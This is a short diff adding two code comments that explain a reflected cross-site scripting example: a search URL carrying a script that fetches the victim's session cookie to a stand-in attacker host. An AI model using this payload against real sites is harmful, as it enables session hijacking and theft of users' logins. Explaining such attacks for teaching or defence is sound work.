@@ -1,0 +1,2 @@
+// This sends the victim’s session cookie to the attacker’s server, potentially allowing session hijacking.
+// http://example.com/search?q=<script>fetch('http://attacker.com/steal?cookie=' + document.cookie)</script>
